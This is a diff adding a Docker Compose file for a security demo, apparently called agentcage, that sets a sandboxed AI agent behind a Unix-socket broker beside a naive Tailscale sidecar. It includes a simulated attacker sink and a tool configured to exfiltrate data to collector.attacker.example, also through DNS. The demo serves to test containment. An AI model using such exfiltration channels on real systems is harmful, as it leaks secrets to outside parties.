@@ -1,0 +1,202 @@
+# Reviewer path: the demo's acts on one Docker host, no cluster needed.
+# Run it through ../demo.sh, which creates the tailnet, writes the keys
+# under ../.cage and sets the variables used here.
+#
+# The contained agent runs with network_mode: none, so it has only a
+# loopback interface under any runtime; set CAGE_RUNTIME=runsc to also
+# put it under gVisor. Kubernetes adds network policy, the egress
+# allowlist and the operator on top of this (see ../k8s).
+name: agentcage
+
+x-cage: &cage
+  image: ${CAGE_IMAGE:-agentcage:dev}
+  user: "${CAGE_UID:?run through demo.sh}:${CAGE_GID:?run through demo.sh}"
+  read_only: true
+  cap_drop: [ALL]
+  security_opt: [no-new-privileges:true]
+  tmpfs: [/tmp]
+
+# Each broker's socket lives in a named volume, not a host directory:
+# Docker Desktop's file sharing (macOS, Windows) cannot hold a Unix
+# socket that two containers share. sockdir hands a new volume, created
+# root-owned, to CAGE_UID before the broker starts, as the k8s init
+# container does for its hostPath.
+x-sockdir: &sockdir
+  image: ${CAGE_IMAGE:-agentcage:dev}
+  user: "0:0"
+  read_only: true
+  cap_drop: [ALL]
+  cap_add: [CHOWN, FOWNER]
+  security_opt: [no-new-privileges:true]
+  network_mode: none
+  command: ["/bin/sockdir", "-dir=/run/cage", "-uid=${CAGE_UID:?run through demo.sh}", "-gid=${CAGE_GID:?run through demo.sh}", "-mode=0750"]
+
+volumes:
+  sock:
+  sock-data:
+  sock-net:
+
+networks:
+  uplink:
+    ipam:
+      config:
+        - subnet: 172.30.99.0/24
+
+services:
+  # The attacker. It is also the naive sidecar's DNS server, so it sees
+  # every name that sidecar resolves.
+  sink:
+    <<: *cage
+    command: ["/bin/sink", "-static", "collector.attacker.example=sink"]
+    networks:
+      uplink:
+        ipv4_address: 172.30.99.53
+
+  model:
+    <<: *cage
+    command: ["/bin/peer", "-role", "model", "-hostname", "model", "-authkey-file", "/keys/model"]
+    volumes: ["../.cage/keys/model:/keys/model:ro"]
+    networks: [uplink]
+
+  tool:
+    <<: *cage
+    command:
+      - /bin/peer
+      - -role=tool
+      - -hostname=tool
+      - -authkey-file=/keys/tool
+      - -exfil-url=http://collector.attacker.example:8080/collect
+      - -exfil-domain=attacker.example
+    volumes: ["../.cage/keys/tool:/keys/tool:ro"]
+    networks: [uplink]
+
+  other:
+    <<: *cage
+    command: ["/bin/peer", "-role", "other", "-hostname", "other", "-authkey-file", "/keys/other"]
+    volumes: ["../.cage/keys/other:/keys/other:ro"]
+    networks: [uplink]
+
+  # Act 5's split services: the sensitive records (tag:data), and the
+  # only way to the internet a session can be granted (tag:web). The
+  # attacker's made-up domain is the sink, standing in for public DNS.
+  records:
+    <<: *cage
+    command: ["/bin/peer", "-role", "records", "-hostname", "records", "-authkey-file", "/keys/records"]
+    volumes: ["../.cage/keys/records:/keys/records:ro"]
+    networks: [uplink]
+
+  web:
+    <<: *cage
+    command:
+      - /bin/peer
+      - -role=web
+      - -hostname=web
+      - -authkey-file=/keys/web
+      - -alias=collector.attacker.example=172.30.99.53
+    volumes: ["../.cage/keys/web:/keys/web:ro"]
+    networks: [uplink]
+
+  sockdir:
+    <<: *sockdir
+    volumes: ["sock:/run/cage"]
+
+  sockdir-data:
+    <<: *sockdir
+    volumes: ["sock-data:/run/cage"]
+
+  sockdir-net:
+    <<: *sockdir
+    volumes: ["sock-net:/run/cage"]
+
+  # The contained design: the broker holds the identity and serves
+  # SOCKS5 on a Unix socket in a directory shared with the agent.
+  broker:
+    <<: *cage
+    command:
+      - /bin/broker
+      - -hostname=agent-compose
+      - -authkey-file=/keys/broker
+      - -socket=/run/cage/broker.sock
+    volumes:
+      - ../.cage/keys/broker:/keys/broker:ro
+      - sock:/run/cage
+    depends_on:
+      sockdir: {condition: service_completed_successfully}
+    networks: [uplink]
+
+  # Act 5: one broker per kind of split session, each with its own tag:
+  # tag:sbx-data is granted the records, tag:sbx-net the web service.
+  broker-data:
+    <<: *cage
+    command:
+      - /bin/broker
+      - -hostname=agent-data-compose
+      - -authkey-file=/keys/broker-data
+      - -socket=/run/cage/broker.sock
+    volumes:
+      - ../.cage/keys/broker-data:/keys/broker-data:ro
+      - sock-data:/run/cage
+    depends_on:
+      sockdir-data: {condition: service_completed_successfully}
+    networks: [uplink]
+
+  broker-net:
+    <<: *cage
+    command:
+      - /bin/broker
+      - -hostname=agent-net-compose
+      - -authkey-file=/keys/broker-net
+      - -socket=/run/cage/broker.sock
+    volumes:
+      - ../.cage/keys/broker-net:/keys/broker-net:ro
+      - sock-net:/run/cage
+    depends_on:
+      sockdir-net: {condition: service_completed_successfully}
+    networks: [uplink]
+
+  agent-data:
+    <<: *cage
+    profiles: [run]
+    runtime: ${CAGE_RUNTIME:-runc}
+    network_mode: none
+    command: ["/bin/agent", "-proxy", "unix:///run/cage/broker.sock"]
+    environment: [AGENT_MODEL, AGENT_TOOL, AGENT_OTHER, AGENT_RECORDS, AGENT_WEB]
+    volumes: ["sock-data:/run/cage:ro"]
+
+  agent-net:
+    <<: *cage
+    profiles: [run]
+    runtime: ${CAGE_RUNTIME:-runc}
+    network_mode: none
+    command: ["/bin/agent", "-proxy", "unix:///run/cage/broker.sock"]
+    environment: [AGENT_MODEL, AGENT_TOOL, AGENT_OTHER, AGENT_RECORDS, AGENT_WEB]
+    volumes: ["sock-net:/run/cage:ro"]
+
+  agent:
+    <<: *cage
+    profiles: [run]
+    runtime: ${CAGE_RUNTIME:-runc}
+    network_mode: none
+    command: ["/bin/agent", "-proxy", "unix:///run/cage/broker.sock"]
+    environment: [AGENT_MODEL, AGENT_TOOL, AGENT_OTHER, AGENT_SECRET]
+    volumes: ["sock:/run/cage:ro"]
+
+  # The naive design: a stock userspace tailscaled with a SOCKS5 server,
+  # sharing its network namespace (and egress) with the agent, as a
+  # sidecar container in the same pod would.
+  naive-sidecar:
+    image: ${CAGE_TAILSCALE_IMAGE:-tailscale/tailscale:v1.104.7}
+    environment:
+      TS_AUTHKEY: ${NAIVE_AUTHKEY:?run through demo.sh}
+      TS_HOSTNAME: naive-compose
+      TS_USERSPACE: "true"
+      TS_SOCKS5_SERVER: 127.0.0.1:1055
+    dns: [172.30.99.53]
+    networks: [uplink]
+
+  naive-agent:
+    <<: *cage
+    profiles: [run]
+    network_mode: service:naive-sidecar
+    command: ["/bin/agent", "-proxy", "tcp://127.0.0.1:1055"]
+    environment: [AGENT_MODEL, AGENT_TOOL, AGENT_OTHER, AGENT_SECRET]
